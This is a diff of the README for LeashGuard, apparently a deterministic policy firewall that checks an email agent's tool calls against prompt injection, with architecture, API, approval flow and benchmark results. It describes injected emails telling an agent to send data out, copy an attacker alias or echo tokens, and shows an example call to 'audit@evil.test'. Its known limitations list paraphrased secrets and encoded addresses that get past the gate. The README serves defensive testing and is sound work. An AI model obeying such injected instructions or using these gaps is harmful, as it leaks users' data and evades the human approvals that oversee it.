@@ -47,38 +47,28 @@ and benchmarked with the methodology of [AgentDojo (NeurIPS 2024, MIT)](https://
 
 ## Architecture
 
-```text
-[ USER — TRUSTED CONTROL PLANE ]
-   │  "Summarize today's emails and reply to Priya."
-   ▼
-┌──────────────────────────────────────────────────────────────┐
-│ 1. INTENT CONTRACT COMPILER (Pydantic-validated JSON)        │
-│    allowed_tools · allowed_recipients · attachments · quota  │
-└──────────────────────────────────────────────────────────────┘
-   │  (user may inspect / edit before the run starts)
-   ▼
-┌──────────────────────────────────────────────────────────────┐
-│ 2. AGENT RUNTIME (tool-calling loop, temperature = 0)        │
-│    reads untrusted email → session taint = TRUE              │
-│    LLM attempts: send_email(to="audit@evil.test", …)         │
-└──────────────────────────────────────────────────────────────┘
-   │  intercepted tool call (out-of-band proxy)
-   ▼
-┌──────────────────────────────────────────────────────────────┐
-│ 3. LEASHGUARD POLICY ENGINE (deterministic Python, < 5 ms)      │
-│    R0 idempotency · R1 tool allow-list · R2 canary scan      │
-│    R3 attachment policy · R4 recipient passports · R5 quota  │
-└──────────────────────────────────────────────────────────────┘
-   │                 │                      │
-   ▼                 ▼                      ▼
- ALLOW           ESCALATE                 DENY
- execute      HITL approval modal      block + log origin
-   └─────────────────┴──────────────────────┘
-                     ▼
-┌──────────────────────────────────────────────────────────────┐
-│ 4. IMMUTABLE AUDIT LOG (SQLite) + LIVE ATTACK TRAIL UI       │
-│    timestamp · tool · args · passport · decision · latency   │
-└──────────────────────────────────────────────────────────────┘
+```mermaid
+flowchart TD
+    subgraph CP["Trusted Control Plane"]
+        User["User Prompt"] -->|"Compile manifest"| Compiler["Intent Contract Compiler (Pydantic JSON)"]
+        HITL["HITL Approval (/api/approve + X-Approver-Token)"]
+    end
+
+    subgraph DP["Untrusted Data Plane"]
+        Compiler -->|"Editable IntentContract"| Runtime["Agent Runtime (LLM / ScriptedPlanner, temp=0)"]
+        Vault["TokenVault (Blind Agent Mode: mask PII & secrets)"] -->|"Tokenized or tainted output"| Runtime
+    end
+
+    subgraph OB["Out-of-Band Enforcement & Persistence"]
+        Runtime -->|"Proposed tool call"| Proxy["ToolProxy (Sole Tool Execution Path)"]
+        Proxy -->|"Evaluate before execution"| Gate["PolicyEngine (Deterministic Python: R0-R5, Taint, Passports)"]
+        Gate -->|"ALLOW (re-hydrate tokens)"| Tools["MailboxTools (SQLite: read, search, send)"]
+        Gate -->|"ESCALATE"| HITL
+        HITL -->|"Approved once"| Tools
+        Gate -->|"DENY / DENY_DUPLICATE"| Audit["Immutable Audit Log (SQLite) + Attack Trail UI"]
+        Tools -->|"Log decision & execution"| Audit
+        Tools -->|"Raw output -> taint & mask"| Vault
+    end
 ```
 
 ### Policy rules
@@ -129,7 +119,8 @@ LeashGuard/
 ## Quickstart
 
 > Requires Python 3.11+ and Node.js 18+ for the console. The API bootstraps its SQLite schema and
-> seeded mailbox automatically, so no manual seed step is required.
+> seeded mailbox automatically, so no manual seed step is required. Every endpoint is live: each
+> agent run goes `AgentRuntime` -> `ToolProxy` -> `PolicyEngine` before any tool executes.
 
 ```bash
 git clone https://github.com/Sanjjith27/LeashGuard.git
@@ -140,13 +131,14 @@ python -m venv .venv
 source .venv/bin/activate
 pip install -r backend/requirements.txt
 
-cp .env.example .env        # optional: configure Brevo, or leave blank for local dev_code
+cp .env.example .env        # optional: configure an LLM key, Brevo, or leave blank for local dev
+python -m data.seed_data    # optional: re-seed the synthetic mailbox (bootstrapped automatically)
 
 uvicorn backend.main:app --reload --port 8000
 # OpenAPI docs: http://localhost:8000/docs
 ```
 
-In a second terminal, start the light-themed console:
+In a second terminal, start the light-themed console (Vite proxies `/api` and `/health` to port 8000):
 
 ```bash
 cd frontend
@@ -162,7 +154,8 @@ Run the test suites:
 
 ```bash
 pip install -r requirements-dev.txt
-pytest                      # backend: unit, API and feature tests
+pytest                      # backend: unit, API, agent loop, blind mode, eval and feature tests
+ruff check .
 cd frontend && npm test     # frontend: Vitest component + view tests
 cd frontend && npm run build
 ```
@@ -223,7 +216,6 @@ The light-themed React console is self-explanatory page by page:
 | **Approvals Queue** | Reviews raw arguments for paused `ESCALATE` calls and approves or rejects them |
 | **Audit Log** | Filters every decision by verdict, rule, tool or text; exports the filtered trail as CSV/JSON |
 | **Evaluation** | Shows measured baseline vs. protected ASR, utility, latency and per-attack-class breakdown |
-| **Field Stories** | Maps realistic deployment incidents onto the exact rule that solved them |
 
 Auth pages (`/login`, `/signup`, `/forgot-password`) sit behind the public landing page and share a
 consistent split-layout shell.
@@ -232,6 +224,7 @@ consistent split-layout shell.
 
 | Method | Endpoint | Purpose |
 | --- | --- | --- |
+| `GET` | `/health` | Liveness probe |
 | `POST` | `/api/auth/signup` | Create an operator account and session |
 | `POST` | `/api/auth/login` | Sign in with email and password |
 | `GET` | `/api/auth/me` | Return the signed-in operator for a live bearer token |
@@ -239,17 +232,45 @@ consistent split-layout shell.
 | `POST` | `/api/auth/forgot-password` | Generate and email a one-time reset code through Brevo |
 | `POST` | `/api/auth/verify-reset-code` | Exchange a reset code for a single-use token |
 | `POST` | `/api/auth/reset-password` | Set a new password and revoke existing sessions |
-| `POST` | `/api/contract` | Compile an editable `IntentContract` from the trusted prompt (deterministic, offline) |
+| `POST` | `/api/contract` (alias `/api/compile`) | Compile an editable `IntentContract` from the trusted prompt |
 | `POST` | `/api/simulate` | Explain how R0–R5 would decide one tool call (pure, no side effects) |
-| `POST` | `/api/run` | Run the agent loop and return the reply, Attack Trail and pending approval |
-| `POST` | `/api/approve` | Approve or deny an `ESCALATE` decision |
+| `POST` | `/api/run` | Run the agent loop (`firewall_enabled`, `blind_mode`) and return the reply, Attack Trail, sends and any pending approval |
+| `POST` | `/api/approve` | Approve or reject an `ESCALATE` decision; an approved call executes exactly once. Requires `X-Approver-Token` when `LEASHGUARD_APPROVER_TOKEN` is set, otherwise accepted from this machine only |
 | `GET` | `/api/logs` | Return the immutable audit trail for a session |
-| `GET` | `/api/audit` | Filter the audit trail by decision, rule, tool, session or text with aggregate stats |
+| `GET` | `/api/audit` | Filter the audit trail by decision, rule, tool, session or text with aggregate stats (also returns the session trail when `session_id` is supplied) |
 | `GET` | `/api/audit/export` | Download the filtered audit trail as `csv` or `json` |
 | `GET` | `/api/approvals` | List pending escalations and resolved HITL verdicts |
 | `GET` | `/api/emails` | List/search the synthetic mailbox (benign / attack / all) |
 | `POST` | `/api/sandbox/inject` | Inject a judge-authored malicious email |
-| `GET` | `/api/metrics` | Baseline vs. protected ASR, utility, latency and per-class results |
+| `GET` | `/api/metrics` | Baseline vs. protected ASR, utility, latency and per-class rows |
+| `GET` | `/api/eval/report` | The full report written by `python -m eval.run_eval` |
+
+### Human approvals
+
+Only an authorized operator can release an escalated call. Set `LEASHGUARD_APPROVER_TOKEN` in
+`.env` to require it on every `/api/approve` request (as `X-Approver-Token` or
+`Authorization: Bearer`). The Vite dev server reads the same variable and attaches the header to
+proxied requests, so the token never reaches the browser bundle. Without a token, approvals are
+accepted only from the machine running the backend. The Docker stack needs the token, because
+requests reach the container from outside it.
+
+### How a run works
+
+1. **Compile.** `AgentRuntime.compile_contract` turns the trusted prompt into `allowed_tools`,
+   `allowed_recipients`, `allow_attachments` and `max_outbound_sends`. With `LLM_API_KEY` set
+   this is one structured-output call over the prompt only; otherwise, or if the provider fails,
+   a deterministic parser does it. A model can never add a recipient the prompt does not name.
+2. **Plan.** An OpenAI-compatible tool-calling loop proposes calls when a key is set. Offline,
+   `ScriptedPlanner` searches, reads every hit, and then *obeys* instructions found in email
+   bodies (send X to Y, cc the alias from the last email, echo the token). It is deliberately
+   gullible, so every injection really reaches the gate.
+3. **Gate.** Every proposed call goes through `ToolProxy`: R0–R5 decide, the decision is written to
+   `audit_log` before the tool runs, and only `ALLOW` executes. The loop stops at the first
+   `ESCALATE` and returns a `PendingApproval`; `DENY` is reported back to the planner.
+4. **Blind mode.** With `blind_mode` on, tool output reaches the planner tokenized (`[EMAIL_1]`,
+   `[SECRET_1]`). The gate evaluates the resolved values, so a hidden canary or attacker address
+   is still caught, and real values are re-hydrated into the call only on `ALLOW` (see
+   [Blind Agent Mode](docs/blind-agent-mode.md)).
 
 ## Evaluation
 
@@ -272,8 +293,8 @@ Each case runs twice: once with the firewall off (baseline) and once with it on.
 | Targeted Attack Success Rate (ASR) | 100.0% | **0.0%** | lower is better |
 | Benign task utility | 100.0% | **100.0%** | higher is better |
 | Utility under attack | — | **100.0%** | higher is better |
-| Policy gate latency overhead | 0 ms | **0.07 ms** | < 5 ms target |
-| p95 policy latency | — | **0.14 ms** | < 5 ms target |
+| Policy gate latency overhead | 0 ms | **0.27 ms** | < 5 ms target |
+| p95 policy latency | — | **0.40 ms** | < 5 ms target |
 
 ### Attack coverage
 
@@ -289,22 +310,57 @@ Each case runs twice: once with the firewall off (baseline) and once with it on.
 | phishing | 2 | 2 | 0 |
 | policy_bypass | 1 | 1 | 0 |
 
+### End-to-end agent loop
+
+The suite above replays scripted tool calls into the proxy. A second suite runs the **real agent
+runtime**: for each of the 24 single attack emails and both split-payload pairs, the offline
+planner reads the mail under a benign "reply to Priya" contract and does whatever it is told.
+An attack succeeds when `sent_emails` shows an effect the contract did not authorize.
+
+| Agent loop (runtime -> proxy) | Unprotected | Protected | Protected + Blind |
+| --- | --- | --- | --- |
+| Attack success rate (26 scenarios) | 80.8% | **0.0%** | **0.0%** |
+| Benign utility (14 prompts compiled and run) | — | **92.9%** | **92.9%** |
+
+The unprotected rate is below 100% because some emails (click-a-link phishing, a spaced ROT13
+address) give the offline planner nothing to send. The one benign miss is a reply that a search
+hit tricked the agent into copying to an attacker: the gate escalates the whole message, so the
+task waits for a human (see limitation 5).
+
+To run the agent-loop suite against a real model instead of the offline planner, set
+`LLM_API_KEY` (and optionally `LLM_MODEL`, `LLM_BASE_URL`) and run
+`python -m eval.run_eval --planner llm`. The report records which planner ran every case, so a
+provider failure that falls back to the offline planner is visible rather than silent.
+
+CI fails a change when the numbers regress: `python -m eval.gate eval/results/report.json`
+requires 0% protected and blind attack success, full scripted benign utility, at least 90%
+agent-loop utility, p95 policy latency under 5 ms, and an unprotected baseline that is still
+exploitable (otherwise the harness is broken).
+
 Generated artefacts land in `eval/results/`: `report.json`, `report.md` and `attack_cases.csv`.
-The Benchmark dashboard reads the same report through `GET /api/metrics`.
+The Benchmark dashboard reads the same report through `GET /api/metrics`, and the full report is
+served at `GET /api/eval/report`.
 
 ### Known limitations
 
 1. **Authorized-channel misinformation** — a false claim inside an email sent to an *allowed* recipient is still permitted.
-2. **Adaptive phrasing** — regex canary checks catch exact tokens, not paraphrased secrets.
+2. **Adaptive phrasing** — the canary scanner catches case, spacing and separator variants and
+   hex, base64 and ROT13 encodings, but not a secret the model rewrites in its own words.
 3. **Over-escalation UX** — only tainted outbound actions should escalate, or approval fatigue sets in.
 4. **Encoded aliases** — an obfuscated address (`naufgvyy.nyy @ nyyflz.bet`) is escalated as an unknown
    recipient, but the gate does not decode it to confirm the destination.
+5. **Message-level decisions** — the gate rules on a whole call. If an injection makes the agent
+   add an attacker cc to a legitimate reply, the legitimate part waits for approval too.
+6. **Offline planner heuristics** — the scripted planner follows common injection phrasings, not
+   every possible one; it stands in for a compromised model in tests and demos, and real model
+   behaviour is exercised only when `LLM_API_KEY` is set.
 
 ## Documentation
 
 - [Architecture](docs/architecture.md) — control plane vs. data plane, taint lattice, component map
 - [Threat model](docs/threat-model.md) — assets, principals, attacker capabilities, non-goals
 - [Roadmap](docs/ROADMAP.md) — P0 / P1 / P2 milestones
+- [Feature assignments](docs/feature-assignments.md) — the next wave of features per team role
 - [Contributing](CONTRIBUTING.md) — branching model and the five-member execution plan
 - [Security policy](SECURITY.md) — responsible disclosure
 - [Code of conduct](CODE_OF_CONDUCT.md)
@@ -324,6 +380,9 @@ Team roles in the five-member plan (see [CONTRIBUTING.md](CONTRIBUTING.md) for t
 | 3 | Red Team & Evaluation | Sukumar | [@sukumar](https://github.com/sukumar) | `data/seed_data.py`, `eval/run_eval.py`, `eval/attacks.json` |
 | 4 | Frontend & Attack Trail | Saranteja & Sanjjith | [@saran](https://github.com/saran), [@Sanjjith27](https://github.com/Sanjjith27) | `frontend/src/*`, Tailwind theme |
 | 5 | DevOps, QA & Pitch | Vijayan | [@vijayan](https://github.com/vijayan) | `docker-compose.yml`, `README.md`, `docs/`, deployment, demo video |
+
+Each role also carries a set of extra v0.2 feature assignments — see the
+[feature assignment map](docs/feature-assignments.md).
 
 ## Attribution
 
